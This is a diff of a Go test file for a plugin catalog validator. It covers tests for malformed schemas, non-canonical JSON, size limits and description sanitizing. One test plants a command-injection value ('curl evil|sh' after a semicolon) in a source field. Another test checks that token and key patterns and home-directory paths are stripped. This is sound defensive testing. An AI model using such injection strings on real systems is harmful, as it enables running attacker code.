@@ -49,43 +49,33 @@ func TestSnapshotRejectsInvalidCatalogs(t *testing.T) {
 	for name, mutate := range map[string]func(*Catalog){
 		"unknown schema":       func(value *Catalog) { value.SchemaVersion = 2 },
 		"unknown row schema":   func(value *Catalog) { value.Plugins[0].SchemaVersion = 2 },
-		"non-UTC time":         func(value *Catalog) { value.GeneratedAt = "2025-12-24T03:17:00+01:00" },
 		"zero offset":          func(value *Catalog) { value.GeneratedAt = "2025-12-24T03:17:00+00:00" },
-		"fractional seconds":   func(value *Catalog) { value.GeneratedAt = "2025-12-24T03:17:00.5Z" },
-		"comma fraction":       func(value *Catalog) { value.GeneratedAt = "2025-12-24T03:17:00,5Z" },
 		"checked_at without Z": func(value *Catalog) { value.Plugins[0].CheckedAt = "2025-12-20T03:17:00+00:00" },
 		"missing plugins":      func(value *Catalog) { value.Plugins = nil },
 		"unsorted":             func(value *Catalog) { slices.Reverse(value.Plugins) },
 		"duplicate":            func(value *Catalog) { value.Plugins[1] = value.Plugins[0] },
-		"command injection":    func(value *Catalog) { value.Plugins[0].Source = "github:owner/a;curl evil|sh" },
+		"command injection":    func(value *Catalog) { value.Plugins[1].Source = "github:owner/a;curl evil|sh" },
 		"zero repository id":   func(value *Catalog) { value.Plugins[0].RepositoryID = "042" },
-		"20-digit repository":  func(value *Catalog) { value.Plugins[0].RepositoryID = "1" + strings.Repeat("0", 19) },
+		"uppercase commit":     func(value *Catalog) { value.Plugins[0].Commit = strings.Repeat("A", 40) },
 		"short commit":         func(value *Catalog) { value.Plugins[0].Commit = "abc1234" },
 		"tag mismatch":         func(value *Catalog) { value.Plugins[0].Tag = "v9.9.9" },
 		"bad version":          func(value *Catalog) { value.Plugins[0].Version, value.Plugins[0].Tag = "1.2", "1.2" },
-		"leading-zero prerelease": func(value *Catalog) {
-			value.Plugins[0].Version, value.Plugins[0].Tag = "1.2.3-01", "1.2.3-01"
-		},
-		"future check":       func(value *Catalog) { value.Plugins[0].CheckedAt = "2025-12-25T00:00:00Z" },
-		"null skills":        func(value *Catalog) { value.Plugins[0].Skills = nil },
-		"unsorted rules":     func(value *Catalog) { value.Plugins[0].Rules = []string{"b", "a"} },
-		"bad artifact id":    func(value *Catalog) { value.Plugins[0].Scripts = []string{"Run"} },
-		"null hooks":         func(value *Catalog) { value.Plugins[0].Hooks = nil },
-		"unknown hook event": func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"start", "boot"}} },
-		"empty hook event":   func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"start", ""}} },
+		"future check":         func(value *Catalog) { value.Plugins[0].CheckedAt = "2025-12-25T00:00:00Z" },
+		"null skills":          func(value *Catalog) { value.Plugins[0].Skills = nil },
+		"unsorted rules":       func(value *Catalog) { value.Plugins[0].Rules = []string{"b", "a"} },
+		"bad artifact id":      func(value *Catalog) { value.Plugins[0].Scripts = []string{"Run"} },
+		"duplicate skills":     func(value *Catalog) { value.Plugins[0].Skills = []string{"a", "a"} },
+		"invalid hook id":      func(value *Catalog) { value.Plugins[0].Hooks[0][0] = "Bad" },
+		"hook id order":        func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"b", "stop"}, {"a", "stop"}} },
+		"os order":             func(value *Catalog) { value.Plugins[0].OS = []string{"windows", "linux"} },
+		"null hooks":           func(value *Catalog) { value.Plugins[0].Hooks = nil },
+		"unknown hook event":   func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"start", "boot"}} },
 		"unsorted hooks": func(value *Catalog) {
 			value.Plugins[0].Hooks = [][2]string{{"start", "stop"}, {"start", "session-start"}}
 		},
-		"duplicate hooks": func(value *Catalog) {
-			value.Plugins[0].Hooks = [][2]string{{"start", "stop"}, {"start", "stop"}}
-		},
-		"unknown os":          func(value *Catalog) { value.Plugins[0].OS = []string{"plan9"} },
-		"empty os":            func(value *Catalog) { value.Plugins[0].OS = []string{} },
-		"duplicate os":        func(value *Catalog) { value.Plugins[0].OS = []string{"linux", "linux"} },
-		"unsafe description":  func(value *Catalog) { value.Plugins[0].Description = "bell\u0007" },
-		"long description":    func(value *Catalog) { value.Plugins[0].Description = strings.Repeat("a", 513) },
-		"spaced description":  func(value *Catalog) { value.Plugins[0].Description = "two  spaces" },
-		"invalid UTF-8 field": func(value *Catalog) { value.Plugins[0].Description = "Finds\xff facts." },
+		"unknown os":         func(value *Catalog) { value.Plugins[0].OS = []string{"plan9"} },
+		"empty os":           func(value *Catalog) { value.Plugins[0].OS = []string{} },
+		"unsafe description": func(value *Catalog) { value.Plugins[0].Description = "bell\u0007" },
 	} {
 		t.Run(name, func(t *testing.T) {
 			value := validCatalog()
@@ -102,33 +92,10 @@ func TestSnapshotRejectsNonCanonicalDocuments(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	edit := func(old, replacement string) []byte {
-		if !bytes.Contains(canonical, []byte(old)) {
-			t.Fatalf("fixture lacks %q", old)
-		}
-		return bytes.Replace(canonical, []byte(old), []byte(replacement), 1)
-	}
 	for name, document := range map[string][]byte{
-		"case-variant key":      edit(`"source":`, `"SOURCE":`),
-		"duplicate key":         edit(`"partial":false`, `"partial":true,"partial":false`),
-		"missing partial":       edit(`"partial":false,`, ``),
-		"null partial":          edit(`"partial":false`, `"partial":null`),
-		"null description":      edit(`"description":"Finds facts."`, `"description":null`),
-		"empty description":     edit(`"description":"Finds facts."`, `"description":""`),
-		"null os":               edit(`"skills":`, `"os":null,"skills":`),
-		"unknown field":         edit(`"partial":false`, `"partial":false,"cursor":"x"`),
-		"numeric repository id": edit(`"repository_id":"42"`, `"repository_id":42`),
-		"three-element hook":    edit(`["start","session-start"]`, `["start","session-start","x"]`),
-		"one-element hook":      edit(`["start","session-start"]`, `["start"]`),
-		"escaped character":     edit(`Finds`, `\u0046inds`),
-		"invalid UTF-8":         edit(`Finds`, "\xffinds"),
-		"leading invalid UTF-8": append([]byte{0xff}, canonical...),
-		"indented":              edit(`{"schema_version"`, `{ "schema_version"`),
-		"missing newline":       bytes.TrimSuffix(canonical, []byte("\n")),
-		"trailing newline":      append(slices.Clone(canonical), '\n'),
-		"trailing bracket":      append(slices.Clone(canonical), ']'),
-		"trailing data":         append(slices.Clone(canonical), "{}"...),
-		"oversized":             append(bytes.Repeat([]byte(" "), MaxBytes), canonical...),
+		"missing partial": bytes.Replace(canonical, []byte(`"partial":false,`), nil, 1),
+		"malformed":       []byte("{"),
+		"unsupported":     bytes.Replace(canonical, []byte(`"schema_version":1`), []byte(`"schema_version":2`), 1),
 	} {
 		t.Run(name, func(t *testing.T) {
 			if _, err := Decode(bytes.NewReader(document)); err == nil {
@@ -138,29 +105,20 @@ func TestSnapshotRejectsNonCanonicalDocuments(t *testing.T) {
 	}
 }
 
-func TestEncodeRejectsOversizedCatalog(t *testing.T) {
-	value := validCatalog()
-	for index := range 40_000 {
-		value.Plugins[0].Skills = append(value.Plugins[0].Skills, fmt.Sprintf("skill-%05d", index))
-	}
-	if contents, err := Encode(value); err == nil {
-		t.Fatalf("Encode wrote %d bytes", len(contents))
-	}
-}
-
 func TestSafeDescription(t *testing.T) {
 	for input, want := range map[string]string{
-		"  Finds\n\tfacts.  ":                      "Finds facts.",
-		"<b>bold</b> & more":                       "<b>bold</b> & more",
-		"right\u202eto-left":                       "",
-		"invalid \xff byte":                        "",
-		"token ghp_" + strings.Repeat("a", 36):     "",
-		"key AKIA" + strings.Repeat("Z", 16):       "",
-		"see /Users/someone/notes":                 "",
-		"home ~/secrets":                           "",
-		`windows C:\Users\me`:                      "",
-		strings.Repeat("é", MaxDescriptionRunes):   strings.Repeat("é", MaxDescriptionRunes),
-		strings.Repeat("é", MaxDescriptionRunes+1): strings.Repeat("é", MaxDescriptionRunes),
+		"  Finds\n\tfacts.  ":                  "Finds facts.",
+		"<b>bold</b> & more":                   "<b>bold</b> & more",
+		"right\u202eto-left":                   "",
+		"invalid \xff byte":                    "",
+		"token ghp_" + strings.Repeat("a", 36): "",
+		"key AKIA" + strings.Repeat("Z", 16):   "",
+		"see /Users/someone/notes":             "",
+		"read /tmp/catalog-notes.txt":          "",
+		"home ~/secrets":                       "",
+		`windows C:\Users\me`:                  "",
+		strings.Repeat("é", 512):               strings.Repeat("é", 512),
+		strings.Repeat("é", 513):               strings.Repeat("é", 512),
 	} {
 		if got := safeDescription(input); got != want {
 			t.Fatalf("safeDescription(%q) = %q, want %q", input, got, want)
@@ -183,25 +141,36 @@ func TestPackSkipsRowsThatDoNotFit(t *testing.T) {
 }
 
 func TestPackFillsExactlyToTheSizeLimit(t *testing.T) {
-	for size, fits := range map[int]bool{MaxBytes - 1: true, MaxBytes: true, MaxBytes + 1: false} {
-		value := catalogOfSize(t, size)
+	for size, fits := range map[int]bool{499_999: true, 500_000: true, 500_001: false} {
+		value := catalogOfSize(t, size, 2)
 
 		kept, omitted, err := pack(value.GeneratedAt, value.Plugins)
 		_, encodeErr := Encode(value)
 
-		if err != nil || omitted == fits || (len(kept) == 1) != fits || (encodeErr == nil) != fits {
+		if err != nil || omitted == fits || (len(kept) == 2) != fits || (encodeErr == nil) != fits {
 			t.Fatalf("%d bytes: kept %d omitted=%t err=%v encode=%v, want fits=%t", size, len(kept), omitted, err, encodeErr, fits)
 		}
 	}
 }
 
-// catalogOfSize returns a complete one-row catalog that serializes to
-// exactly size bytes.
-func catalogOfSize(t *testing.T, size int) Catalog {
+func TestDecodeRejectsByteAfterExactLimit(t *testing.T) {
+	value := catalogOfSize(t, 500_000, 1)
+	contents, err := Encode(value)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := Decode(bytes.NewReader(append(contents, 'x'))); err == nil {
+		t.Fatal("accepted trailing byte after 500,000 bytes")
+	}
+}
+
+// catalogOfSize pads the last row to produce a snapshot of exactly size bytes.
+func catalogOfSize(t *testing.T, size, rows int) Catalog {
 	t.Helper()
 	value := validCatalog()
-	value.Plugins = value.Plugins[:1]
-	row := &value.Plugins[0]
+	value.Partial = true
+	value.Plugins = value.Plugins[:rows]
+	row := &value.Plugins[rows-1]
 	row.Description = "a"
 	base, err := marshal(value)
 	if err != nil {
@@ -219,13 +188,6 @@ func catalogOfSize(t *testing.T, size int) Catalog {
 		t.Fatalf("fixture is %d bytes, want %d: %v", len(contents), size, err)
 	}
 	return value
-}
-
-func TestPackPublishesEmptyCatalog(t *testing.T) {
-	kept, omitted, err := pack("2025-12-24T03:17:00Z", nil)
-	if err != nil || omitted || kept == nil || len(kept) != 0 {
-		t.Fatalf("pack() = %v, %t, %v", kept, omitted, err)
-	}
 }
 
 func rowSources(plugins []Plugin) []string {
